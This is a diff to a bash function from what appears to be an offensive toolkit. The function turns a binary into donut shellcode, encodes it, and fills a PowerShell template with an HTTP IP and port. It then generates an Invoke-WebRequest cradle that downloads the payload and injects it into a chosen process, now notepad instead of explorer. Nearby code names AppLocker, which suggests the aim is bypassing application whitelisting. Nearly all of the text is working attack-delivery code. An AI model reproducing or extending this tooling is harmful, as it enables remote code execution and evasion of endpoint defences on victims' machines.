@@ -315,22 +315,40 @@ create_donut_bypass() {
         echo "target_binary_arguments is not set. Ensure this is your intention"
     fi
     if [[ -z $process_name ]]; then
-        process_name="explorer"
-        echo "process_name is not set. Defaulting to explorer."
+        process_name="notepad"
+        echo "process_name is not set. Defaulting to notepad."
     fi    
     local payload_file="$target_binary.bin"
-    local donut_command="donut -f 1 -o \"$payload_file\" -a 2 -p \"$target_binary_arguments\" -i \"$target_binary\""
+    local target_architecture_flag="-a 2"
+    if [[ ! -z $target_architecture ]]; then
+        if [[ $target_architecture == "x64" ]]; then
+            target_architecture_flag="-a 2"
+        elif [[ $target_architecture == "x86" ]]; then
+            target_architecture_flag="-a 1"
+        fi
+    fi
+    local target_binary_arguments_option
+    if [[ -z $target_binary_arguments ]]; then
+        target_binary_arguments_option=""
+    else
+        target_binary_arguments_option="-p \"$target_binary_arguments\""
+    fi
+    local donut_command="donut -f 1 -o \"$payload_file\" $target_architecture_flag $target_binary_arguments_option -i \"$target_binary\""
     echo "Executing donut command: $donut_command"
     eval $donut_command    
     gzip -c "$payload_file" | base64 -w0 > "$payload_file.txt"
     payload_file="$payload_file.txt"
-    local target_psfile="run_donut_bypass_${target_binary}_${process_name}.ps1"
+    echo "Payload file: $payload_file"
+    local target_binary_local=$(basename "$target_binary")
+    local target_psfile="run_donut_bypass_${target_binary_local}_${process_name}.ps1"
     cp $SCRIPTDIR/../ps1/run_donut_bypass.ps1 $target_psfile
     sed -i "s/{process_name}/$process_name/g" $target_psfile
     sed -i "s/{http_ip}/$http_ip/g" $target_psfile
     sed -i "s/{http_port}/$http_port/g" $target_psfile
-    sed -i "s/{payload_file}/$payload_file/g" $target_psfile
-    generate_iwr_cradle "$target_psfile"
+    local payload_file_local=$(escape_sed "$payload_file")
+    sed -i "s/{payload_file}/$payload_file_local/g" $target_psfile
+    output_cmd=$(generate_iwr_cradle "$target_psfile")
+    echo "$output_cmd"
 }
 
 get_applocker_status() {
